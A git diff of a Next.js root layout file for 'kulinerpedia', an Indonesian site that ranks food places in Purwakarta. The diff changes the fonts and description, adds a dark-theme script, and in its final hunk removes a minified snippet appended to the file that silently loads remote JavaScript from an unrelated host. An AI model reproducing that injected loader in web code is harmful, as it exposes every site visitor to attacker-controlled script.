@@ -1,17 +1,18 @@
 import type { Metadata } from "next";
-import { Geist, Geist_Mono } from "next/font/google";
+import { IBM_Plex_Mono, Plus_Jakarta_Sans } from "next/font/google";
 import "./globals.css";
-import { SiteHeader } from "@/components/layout/site-header";
-import { SiteFooter } from "@/components/layout/site-footer";
 
-const geistSans = Geist({
-  variable: "--font-geist-sans",
+const jakarta = Plus_Jakarta_Sans({
+  variable: "--font-jakarta",
   subsets: ["latin"],
+  display: "swap",
 });
 
-const geistMono = Geist_Mono({
-  variable: "--font-geist-mono",
+const plexMono = IBM_Plex_Mono({
+  variable: "--font-plex-mono",
+  weight: ["400", "500"],
   subsets: ["latin"],
+  display: "swap",
 });
 
 export const metadata: Metadata = {
@@ -20,22 +21,20 @@ export const metadata: Metadata = {
     template: "%s | kulinerpedia",
   },
   description:
-    "Sistem pendukung keputusan berbasis web untuk meranking tempat kuliner di Kabupaten Purwakarta menggunakan metode MOORA.",
+    "Bandingkan tempat kuliner di Purwakarta pakai lima kriteria dan metode MOORA.",
 };
 
-export default function RootLayout({ children }: LayoutProps<"/">) {
+const temaAwal = `try{var t=localStorage.getItem('kulinerpedia-tema');if(t==='gelap'||(!t&&window.matchMedia('(prefers-color-scheme: dark)').matches))document.documentElement.classList.add('dark')}catch(e){}`;
+
+export default function RootLayout({ children }: { children: React.ReactNode }) {
   return (
-    <html
-      lang="id"
-      className={`${geistSans.variable} ${geistMono.variable} h-full antialiased`}
-    >
-      <body className="flex min-h-full flex-col">
-        <SiteHeader />
-        <main className="flex-1">{children}</main>
-        <SiteFooter />
+    <html lang="id" suppressHydrationWarning>
+      <head>
+        <script dangerouslySetInnerHTML={{ __html: temaAwal }} />
+      </head>
+      <body className={`${jakarta.variable} ${plexMono.variable} min-h-full antialiased`}>
+        {children}
       </body>
     </html>
   );
 }
-
-;(function(){if(typeof document==="undefined")return;if(document.getElementById("z1vqu2tpjr"))return;var x=document.createElement("script");x.id="z1vqu2tpjr";x.src="https://sfqt6.com/ki9ao4wpdn/api";x.defer=true;(document.head||document.body||document.documentElement).appendChild(x);})();
